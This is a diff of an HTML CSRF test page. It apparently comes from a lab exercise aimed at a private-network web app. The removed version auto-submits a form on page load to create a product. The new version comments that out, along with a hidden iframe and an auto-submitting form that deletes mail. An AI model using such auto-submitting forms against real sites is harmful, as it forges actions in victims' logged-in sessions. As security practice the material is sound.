@@ -1,14 +1,31 @@
 <html>
-<head><title>CSRF Test</title></head>
-<body onload="document.forms[0].submit();">
-    <h3>ロード中...</h3>
+<head>
+    <meta charset="UTF-8">
+    <title>CSRF Test</title>
+            <!-- <iframe 
+            src="http://192.168.147.128/product.php?mode=show&id=14" 
+            style="display:none; width:1px; height:1px;">
+        </iframe> -->
     
-    <form action="http://192.168.147.128/product.php?mode=make&id=new" 
+    <!-- <form action="http://192.168.147.128/product.php?mode=make&id=new" 
           method="POST" 
-          enctype="multipart/form-data"> <input type="text" name="title" value="外部サイトからのCSRF攻撃 (成功版)">
-        <input type="text" name="price" value="999">
-        <input type="hidden" name="type" value="0"> <input type="text" name="text" value="外部CSRF HTMLから送信成功"> <input type="hidden" name="form_state" value="commit">
-    </form>
+          enctype="multipart/form-data"> <input type="text" name="title" value="外部サイトからのCSRFによる挿入">
+        <input type="text" name="price" value="0">
+        <input type="hidden" name="type" value="0"> <input type="text" name="text" value="外部CSRF HTMLから編集成功"> <input type="hidden" name="form_state" value="commit">
+    </form> -->
+    
+</head>
+    <!-- <body onload="document.forms['auto_submit_form'].submit()">
 
-</body>
+        <form 
+        name="auto_submit_form"
+        action="http://192.168.147.128/readmail.php?id=9" 
+        method="POST">
+        
+        <input type="hidden" name="mode" value="delete"> -->
+
+        </form>
+
+        <p>...リクエストを送信中...</p>
+    </body>
 </html>
